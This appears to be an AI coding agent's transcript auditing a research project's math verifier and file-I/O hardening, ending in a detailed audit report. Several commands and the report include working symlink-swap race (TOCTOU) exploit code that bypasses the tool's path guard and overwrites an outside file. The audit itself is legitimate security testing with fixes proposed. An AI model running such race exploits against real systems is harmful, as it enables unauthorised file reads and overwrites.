@@ -933,3 +933,305 @@ Theorem 2.2 (Factual gauge nonidentification) .
 > build · deepseek-v4.1-flash
 ← Write /tmp/s26_audit/s26_sweep.py
 Created file successfully: /tmp/s26_audit/s26_sweep.py
+> build · deepseek-v4.1-flash
+$ cd /tmp/s26_audit && python3 -I -B s26_sweep.py 2>&1 | tail -5
+Traceback (most recent call last):
+  File "/tmp/s26_audit/s26_sweep.py", line 88, in <module>
+    for th,C,q0,a0,a1,ap,h,eps in itertools.product(theta_pool,C_pool,q_pool,a_pool,a_pool,F(-4,3),h_pool,eps_pool):
+                                  ~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+TypeError: 'Fraction' object is not iterable
+> build · deepseek-v4.1-flash
+$ cd /tmp/s26_audit && sed -i 's/a_pool,a_pool,F(-4,3),h_pool/a_pool,a_pool,[F(-4,3)],h_pool/' s26_sweep.py && python3 -I -B s26_sweep.py 2>&1 | tail -5
+sweep checks=65946 fails=0
+> build · deepseek-v4.1-flash
+$ cd /home/shahid/.cache/aletheia-snaps/s26-dsgo && python3 - <<'EOF'
+import json
+d=json.load(open('counterfactual_holonomy_certificate.json'))
+t2=d['payload']['theorem2_gauge_anisotropy']
+for c in t2['diagonal_anisotropy_cases']:
+    print(c['cf_err_sq'], c['rr_err_sq'], c['recovered_theta_c_trace'], c['sigma12_observed'])
+print(json.dumps(t2['isotropic_negative_control'],indent=0))
+t1=d['payload']['theorem1_paper_reproduction']
+print(json.dumps(t1['variance_matched_transport_cases'],indent=0)[:1200])
+EOF
+0 1261/900 1 -1/4
+0 31525/9216 -5/2 9/256
+0 1261/3600 3/4 -7/27
+{
+"commutator_zero": true,
+"recovery_rejected_cleanly": true,
+"sigma12_zero": true,
+"stabilizer_preserves_cov": true
+}
+[
+{
+"alpha_bayes": "32/25",
+"bayes_le_vm": true,
+"label": "pythagorean_3_4_to_4_3",
+"mse_bayes": "49/225",
+"mse_rr": "49/144",
+"mse_vm": "2/9",
+"q0": "1/2",
+"rho_vm": "4/3",
+"rho_vm_sq_exact": true,
+"u": "3/4",
+"u_prime": "4/3",
+"vm_strictly_beats_rr": true
+},
+{
+"alpha_bayes": "288/169",
+"bayes_le_vm": true,
+"label": "pythagorean_5_12_to_12_5",
+"mse_bayes": "14161/4225",
+"mse_rr": "14161/3600",
+"mse_vm": "98/25",
+"q0": "1",
+"rho_vm": "12/5",
+"rho_vm_sq_exact": true,
+"u": "5/12",
+"u_prime": "12/5",
+"vm_strictly_beats_rr": true
+},
+{
+"alpha_bayes": "0",
+"bayes_le_vm": true,
+"label": "symmetric_q0_zero_control",
+"mse_bayes": "2",
+"mse_rr": "4",
+"mse_vm": "4",
+"q0": "0",
+"rho_vm": "1",
+"rho_vm_sq_exact": true,
+"u": "-1",
+"u_prime": "1",
+"vm_strictly_beats_rr": false
+}
+]
+> build · deepseek-v4.1-flash
+$ cd /tmp/s26_audit && python3 - <<'EOF'
+from fractions import Fraction as F
+def mv(a,v): return (a[0][0]*v[0]+a[0][1]*v[1], a[1][0]*v[0]+a[1][1]*v[1])
+def vsub(a,b): return (a[0]-b[0],a[1]-b[1])
+def n2(v): return v[0]*v[0]+v[1]*v[1]
+def step(th,C,q0,a,h,eps):
+    u=F(th)*C*(2*q0+a*h); return (h*(eps[0]-u*eps[1]), h*(u*eps[0]+eps[1]))
+eps=(F(7,3),F(-2,5))
+for th,C,q0,a,ap,h in [(1,F(1),F(0),F(-1),F(1),F(1,2)),(-1,F(5,2),F(1,3),F(-2),F(3),F(1,4)),(1,F(3,4),F(-1,2),F(5,3),F(-4,3),F(1,3))]:
+    xo=step(th,C,q0,a,h,eps); yc=step(th,C,q0,ap,h,eps)
+    print(n2(vsub(yc,xo)))
+EOF
+1261/900
+31525/9216
+1261/3600
+> build · deepseek-v4.1-flash
+$ cd /tmp/s26_audit && python3 - <<'EOF'
+import ctypes, io, os, shutil, tempfile, threading, time
+from contextlib import redirect_stdout, redirect_stderr
+from pathlib import Path
+import sys
+sys.path.insert(0,"/home/shahid/.cache/aletheia-snaps/s26-dsgo")
+import counterfactual_holonomy_audit as aud
+cert = Path("/home/shahid/.cache/aletheia-snaps/s26-dsgo/counterfactual_holonomy_certificate.json").read_bytes()
+base = Path(tempfile.mkdtemp(prefix="s26cli_")); b=base/"t"; b.mkdir()
+out=b/"outside"; out.mkdir(); (out/"cert.json").write_bytes(cert)
+p=b/"p"; p.mkdir(); (p/"cert.json").write_bytes(b"NOT_A_CERT\n")
+q=b/"q"; q.symlink_to(out)
+libc=ctypes.CDLL(None,use_errno=True); SYS=316; AT=-100; EX=2
+def xch(a,c): return libc.syscall(SYS,AT,str(a).encode(),AT,str(c).encode(),EX)
+stop=threading.Event()
+def atk():
+    while not stop.is_set():
+        if xch(p,q)!=0: return
+th=threading.Thread(target=atk,daemon=True); th.start()
+ok=0; att=0; t0=time.time()
+while time.time()-t0<12 and ok==0:
+    att+=1
+    with redirect_stdout(io.StringIO()), redirect_stderr(io.StringIO()):
+        rc=aud.main(["--check",str(p/"cert.json")])
+    if rc==0: ok=1
+stop.set(); th.join(timeout=2)
+print(f"CLI --check attempts={att} spurious_success={ok} => {'BYPASS CONFIRMED' if ok else 'not observed'}")
+shutil.rmtree(base,ignore_errors=True)
+EOF
+CLI --check attempts=66 spurious_success=1 => BYPASS CONFIRMED
+> build · deepseek-v4.1-flash
+$ cd /tmp/s26_audit && python3 - <<'EOF'
+import ctypes, io, shutil, tempfile, threading, time
+from contextlib import redirect_stdout, redirect_stderr
+from pathlib import Path
+import sys
+sys.path.insert(0,"/home/shahid/.cache/aletheia-snaps/s26-dsgo")
+import counterfactual_holonomy_audit as aud
+cert = Path("/home/shahid/.cache/aletheia-snaps/s26-dsgo/counterfactual_holonomy_certificate.json").read_bytes()
+base=Path(tempfile.mkdtemp(prefix="s26wcli_")); b=base/"t"; b.mkdir()
+out=b/"outside"; out.mkdir(); victim=out/"cert.json"; victim.write_bytes(b"PRESERVE\n")
+p=b/"p"; p.mkdir(); (p/"cert.json").write_bytes(b"OLD\n")
+q=b/"q"; q.symlink_to(out)
+libc=ctypes.CDLL(None,use_errno=True); SYS=316; AT=-100; EX=2
+def xch(a,c): return libc.syscall(SYS,AT,str(a).encode(),AT,str(c).encode(),EX)
+stop=threading.Event()
+def atk():
+    while not stop.is_set():
+        if xch(p,q)!=0: return
+th=threading.Thread(target=atk,daemon=True); th.start()
+ok=0; att=0; t0=time.time()
+while time.time()-t0<12 and ok==0:
+    att+=1
+    with redirect_stdout(io.StringIO()), redirect_stderr(io.StringIO()):
+        rc=aud.main(["--write",str(p/"cert.json")])
+    if victim.read_bytes()==cert: ok=1
+stop.set(); th.join(timeout=2)
+print(f"CLI --write attempts={att} outside_victim_clobbered={ok} => {'BYPASS CONFIRMED' if ok else 'not observed'}")
+shutil.rmtree(base,ignore_errors=True)
+EOF
+CLI --write attempts=85 outside_victim_clobbered=1 => BYPASS CONFIRMED
+> build · deepseek-v4.1-flash
+$ cd /home/shahid/.cache/aletheia-snaps/s26-dsgo && ls -la && find . -name "__pycache__" -o -name "*.pyc" | head
+total 140
+drwxr-xr-x 1 shahid shahid   366 Nov 23 04:29 .
+drwx------ 1 shahid shahid    28 Nov 23 04:33 ..
+-rw-r--r-- 1 shahid shahid 14281 Nov 23 04:13 counterfactual_holonomy_audit.py
+-rw-r--r-- 1 shahid shahid  8048 Nov 23 04:09 counterfactual_holonomy_certificate.json
+-rw-r--r-- 1 shahid shahid 57435 Nov 23 04:12 counterfactual_holonomy_oracle.py
+-rw-r--r-- 1 shahid shahid 22695 Nov 23 04:15 COUNTERFACTUAL_HOLONOMY_REPORT.md
+drwxr-xr-x 1 shahid shahid   182 Nov 23 04:29 __pycache__
+-rw-r--r-- 1 shahid shahid 31206 Nov 23 04:12 test_counterfactual_holonomy_r5.py
+./__pycache__
+./__pycache__/counterfactual_holonomy_audit.cpython-314.pyc
+./__pycache__/counterfactual_holonomy_oracle.cpython-314.pyc
+> build · deepseek-v4.1-flash
+$ rm -rf /tmp/s26_audit /tmp/s26toctou_* /tmp/s26zone_* /tmp/s26cli_* /tmp/s26wcli_* /tmp/s26delcwd.* 2>/dev/null; ls -d /tmp/s26* /tmp/s26_audit 2>/dev/null; echo "scratch-clean"
+scratch-clean
+$ cd /home/shahid/.cache/aletheia-snaps/s26-dsgo && rm -rf __pycache__ && ls -la && sha256sum counterfactual_holonomy_certificate.json counterfactual_holonomy_oracle.py counterfactual_holonomy_audit.py test_counterfactual_holonomy_r5.py COUNTERFACTUAL_HOLONOMY_REPORT.md
+total 140
+drwxr-xr-x 1 shahid shahid   344 Nov 23 04:34 .
+drwx------ 1 shahid shahid    28 Nov 23 04:33 ..
+-rw-r--r-- 1 shahid shahid 14281 Nov 23 04:13 counterfactual_holonomy_audit.py
+-rw-r--r-- 1 shahid shahid  8048 Nov 23 04:09 counterfactual_holonomy_certificate.json
+-rw-r--r-- 1 shahid shahid 57435 Nov 23 04:12 counterfactual_holonomy_oracle.py
+-rw-r--r-- 1 shahid shahid 22695 Nov 23 04:15 COUNTERFACTUAL_HOLONOMY_REPORT.md
+-rw-r--r-- 1 shahid shahid 31206 Nov 23 04:12 test_counterfactual_holonomy_r5.py
+9683b5ad994bb9a23e74d5c6a934fa41e90c795b734eaabfc90d84cf06fe3eed  counterfactual_holonomy_certificate.json
+a310acce19816b715c46f8f7ca517cefcce3b73cb2b9fb85c39777f074bb6f22  counterfactual_holonomy_oracle.py
+18c34c6ff95e761bfa9eadd57753bd95c9967223b30a6578dccfe22970073e0d  counterfactual_holonomy_audit.py
+34a259decb0514c6ea9892c0f9bf473049db79ef6e5d03682ae66b606b123210  test_counterfactual_holonomy_r5.py
+64e495f0b2998ebf620e046602c7ab876b66c75d11607351f7102a143b7fcd72  COUNTERFACTUAL_HOLONOMY_REPORT.md
+> build · deepseek-v4.1-flash
+## Verdict: **PARTIAL / FRAGILE**
+
+The pure‑ℚ mathematical core is **fully VERIFIED** by a zero‑shared‑code verifier (278 exact assertions + a 65,946‑case rational sweep, 0 failures) and the in‑repo test/certificate gates all pass. The Zone‑B file‑I/O hardening is **FRAGILE**: I confirmed two real defects, including an intermediate‑component symlink TOCTOU that lets `--check`/`--write` operate on an attacker‑chosen path.
+
+All work was sequential; `OPENBLAS_NUM_THREADS=1 OMP_NUM_THREADS=1`; scratch kept in `/tmp` and removed; **no file in cwd was modified** (I removed the `__pycache__` Python created during probing; final file hashes unchanged).
+
+---
+
+## 1. Gate results (step 1)
+
+| Command | Result |
+|---|---|
+| `python3 -I -B test_counterfactual_holonomy_r5.py` | `Ran 7 tests … OK` |
+| `python3 -I -O -B test_counterfactual_holonomy_r5.py` | `Ran 7 tests … OK` |
+| `python3 -I -B -W error test_counterfactual_holonomy_r5.py` | `Ran 7 tests … OK` |
+| `python3 {-I -B, -I -O -B, -I -B -W error} counterfactual_holonomy_audit.py --check counterfactual_holonomy_certificate.json` | `OK … payload_sha256=8c0aa550… certificate_sha256=f92fd218…`, rc=0 ×3 |
+
+Reproducibility: `--standalone --json` under `PYTHONHASHSEED={0,42,1337}` × the 3 flag sets (9 runs) always produced sha256 `9683b5ad…3eed`, identical to the on‑disk certificate (report line 11). `payload_sha256` / `certificate_sha256` recomputed from scratch match report lines 9–10.
+
+---
+
+## 2. Independent pure‑Q verifier (step 2)
+
+A standalone `/tmp` script (own `Fraction` matrix/vector algebra, own quadrature, only stdlib) importing **nothing** from the oracle/audit:
+
+- **278/278 exact checks pass, 0 failures.**
+- A second exhaustive small‑rational sweep: **65,946/65,946 checks pass, 0 failures**, confirming the identities are generic, not cherry‑picked.
+
+Coverage and results:
+
+- **Theorem 1:** Eq. (56) closed form `Δx = h(I+θC(2q₀+ah)J)ε` equals exact trapezoid/polynomial integration; bracket `[X_a,X_ε]=(0,2θCaJε)` and higher brackets vanish; Cayley `R(u)=(I−uJ)⁻¹(I+uJ)` is orthogonal/det 1 with `M₊=M₋R(u)` and `M₊M₊ᵀ=M₋M₋ᵀ=h²(1+u²)I`; risk `4C²h⁴` vs midpoint `4C²h⁴/(1+k²)` and gap `1+k²` for 5 `(C,h) × θ=±1`; variance‑matched `ρ²=(1+u′²)/(1+u²)` and exact chain Bayes < VM < RR on both Pythagorean cases, tie at q₀=0.
+- **Theorem 2:** diagonal `Σ₁₂` identity and exact θC recovery; coordinate‑free `[Σ_Δx,Σ_ε]=h²θC(2q₀+ah)Δ_λ²J` and trace recovery on `[[5,2],[2,3]]` (Δ²=20) and `[[7,−3],[−3,4]]` (Δ²=45); zero‑error ε inversion; isotropic `4·I` negative control (Σ₁₂=0, commutator 0, stabilised by R, recovery rejected).
+- **Theorem 3:** `det[Δx₁,Δx₂]`, norm‑difference and `‖Δx₂−Δx₁‖²` identities; both recoveries; 1‑line extrapolation exact; degenerate `a₀+a₁=0`; symmetric degeneracy `4q₀+(3a₀+a₁)h=0` (sign still gives θ, universal formula returns −3/2); quadratic `two_step_err_sq/h⁶=3825/2` with RR sequence `7281/8, 33129/32, 140985/128, 581337/512`; resonance 0; self‑advection 2‑step bias `9/20` and 3‑step closure; curved encoder `−9/56`, MSE `729/6400`.
+- **Theorem 4:** multiplicative ratio exact 0 (additive `h(a′−a)ε`); mixed 2×2 recovery exact, 1‑step failures `−9/16,−3/4,−21/40,−2/3`; singular `a₀=a₁` witness divergence `35/2`.
+- **Certificate cross‑check:** every audited stored value recomputed independently matches, including the digest chain.
+
+**Paper fidelity (Law‑1/N0):** fetched `arxiv.org/html/2611.24778v1` (1.47 MB). Eq. (56) is exactly `q̇=a, ẋ=(I₂+2θCqJ)ε`; the paper's exact flow, Theorem 3.6 bound `4C²h⁴/(1+C²h²) ≤ inf sup E‖δ−Y‖² ≤ 4C²h⁴`, and Appendix E.4 multiplicative/encoder‑curvature counterexamples all match the report verbatim. All six cited 2026 arXiv IDs resolve with matching titles.
+
+---
+
+## 3. Defects (with exact minimal repros)
+
+### D1 — **Intermediate‑component symlink TOCTOU bypasses the path guard** (security relevant)
+
+`counterfactual_holonomy_audit.py` checks components with `os.lstat` (`_walk_raw_components`, lines 55–61), then later calls `os.open(..., O_NOFOLLOW, ...)` (lines 86 and 118). `O_NOFOLLOW` protects only the **final** component. Swapping a checked real directory for a symlink between those calls redirects the open.
+
+Minimal repro (x86‑64; `SYS_renameat2=316`, `RENAME_EXCHANGE=2`):
+
+```python
+import ctypes, tempfile, threading, sys
+from pathlib import Path
+sys.path.insert(0, "/home/shahid/.cache/aletheia-snaps/s26-dsgo")
+import counterfactual_holonomy_audit as aud
+
+libc = ctypes.CDLL(None, use_errno=True)
+def xch(a, b):  # atomic exchange, AT_FDCWD, RENAME_EXCHANGE
+    return libc.syscall(316, -100, str(a).encode(), -100, str(b).encode(), 2)
+
+base = Path(tempfile.mkdtemp(prefix="toctou_"))
+out = base/"outside"; out.mkdir(); (out/"cert.json").write_bytes(b"OUTSIDE_SECRET\n")
+p = base/"p"; p.mkdir(); (p/"cert.json").write_bytes(b"SAFE\n")
+q = base/"q"; q.symlink_to(out)
+
+stop = threading.Event()
+def swap():
+    while not stop.is_set():
+        if xch(p, q) != 0: return
+threading.Thread(target=swap, daemon=True).start()
+
+for _ in range(20000):
+    try:
+        if aud.read_regular_file_bytes(p/"cert.json") == b"OUTSIDE_SECRET\n":
+            print("BYPASS"); break
+    except Exception:
+        pass
+stop.set()
+```
+
+Observed: `BYPASS` within **41–711 attempts** (agent must be able to rename/exchange entries in an ancestor directory of the audited path).
+
+Same race against the CLI:
+- `aud.main(["--check", str(p/"cert.json")])` where `p/cert.json` is `b"NOT_A_CERT\n"` and `outside/cert.json` is the canonical certificate → **rc=0 (spurious validation) in 66 attempts**.
+- `aud.main(["--write", str(p/"cert.json")])` with victim `outside/cert.json = b"PRESERVE\n"` → victim **overwritten with the certificate bytes in 85 attempts**.
+
+Fix: resolve components through directory file descriptors (`openat` with `O_NOFOLLOW|O_DIRECTORY` per component), or Linux `openat2(RESOLVE_NO_SYMLINKS|RESOLVE_BENEATH)`, and `fstat`/`/proc/self/fd`‑verify the leaf.
+
+### D2 — **Deleted cwd yields an uncaught `FileNotFoundError` (traceback, rc=1)** (low severity, fails loud but not typed)
+
+`require_safe_path` line 76 calls `Path.cwd()`; `main` only catches `CounterfactualHolonomyError` (line 308).
+
+```sh
+D=$(mktemp -d /tmp/s26delcwd.XXXXXX); cd "$D" && rmdir "$D"
+python3 -I -B /home/shahid/.cache/aletheia-snaps/s26-dsgo/counterfactual_holonomy_audit.py --check rel.json
+```
+
+Observed: traceback ending `FileNotFoundError: [Errno 2] ...` in `pathlib.cwd()`, **exit 1**, no JSON error. Expected typed `PATH_STAT_ERROR`/`FILE_READ_ERROR` and rc=2. No path bypass.
+
+### D3 — **The in‑repo “zero‑shared‑code independent audit” is partial and not literally zero‑shared‑code** (defense‑in‑depth / prose honesty)
+
+`counterfactual_holonomy_audit.py` lines 23–34 import 10 symbols from the oracle (`parse_exact_rational`, `validate_certificate_payload`, etc.). `independent_audit_payload` passes payloads with:
+- all four `two_step_err_sq_div_h6` set to `"1"` (lines 190–192 only test **constancy**, never that the constant is 3825/2);
+- `cayley_so2_gauge_exact=False`, `general_psd…commutator_identity_exact=False`, `self_advection…two_step_err_x2="0"`, `summary.float_count_on_trust_path=7` (all ignored).
+
+Also `"step2_nilpotent_exact": True` is **hard‑coded** (oracle line 588) and not used in `t1_flags`; `summary.{float_count,bare_assert_count,rng_calls}` are hard‑coded zeros (lines 1219–1221).
+
+This is **not CLI‑exploitable**: `check_certificate_file` runs `validate_certificate_payload(full_replay=True)` first (verified: a re‑signed changed value is rejected with `REPLAY_MISMATCH`). It does weaken the claimed defense‑in‑depth; my external verifier covers these gaps.
+
+---
+
+## 4. Zone‑B probes that **held**
+
+`lone-surrogate Path` → `INVALID_UTF8_SURROGATE`; `/proc/kallsyms` → `FILE_TOO_LARGE` in 0.008 s (no hang/OOM); `chmod 000` → `FILE_READ_ERROR`; `hardlink --write` → `HARDLINK_FORBIDDEN` with original preserved; FIFO read → `NON_REGULAR_FILE`, write → `FILE_WRITE_ERROR` (no hang); `--check --json` / `--write --json` / `--check --help` → `INVALID_PATH_ARG`; duplicate key → `DUPLICATE_JSON_KEY`; float → `FLOAT_LITERAL_FORBIDDEN`; `NaN`/`Infinity` → `NONFINITE_LITERAL_FORBIDDEN`; 1001/5000‑digit ints → `INT_DIGIT_LIMIT`; depth‑65 → `JSON_DEPTH_LIMIT`; final‑symlink read/write rejected and no target created; non‑canonical bytes → `NON_CANONICAL_BYTES`; re‑signed tampered payload → `REPLAY_MISMATCH`.
+
+The report's “41/41 Zone‑B fuzzer” and mutation/BoolOp counts are external‑harness claims not reproducible here; they are scoped to that corpus and did not include D1/D2. The specific S21F‑BUG‑01..03 / `sym/../real` / hardlink / flag‑like / surrogate / digest / 5,000‑digit / depth‑65 claims **do** hold.
+
+## 5. Law‑4 `N0`/`N1` honesty
+
+Honest. The source paper is real and Eq. (56), Theorem 3.6 and Appendix E.4 match. Classical N0 attributions (DiD, Bai 2009, Hermann–Krener/Sussmann, Magnus, Pearl) are real and correctly characterised; all six 2026 citations exist with matching titles. The report explicitly scopes its results as relaxations of the paper's two assumptions and disclaims `N2` and empirical vision‑benchmark gains. Two wording nuances only: “Bayes midpoint strictly optimal” is minimax‑optimal (it attains the paper's lower bound); for non‑Gaussian isotropic ε it need not be the exact posterior mean. And “zero‑shared‑code” is not literal (D3).
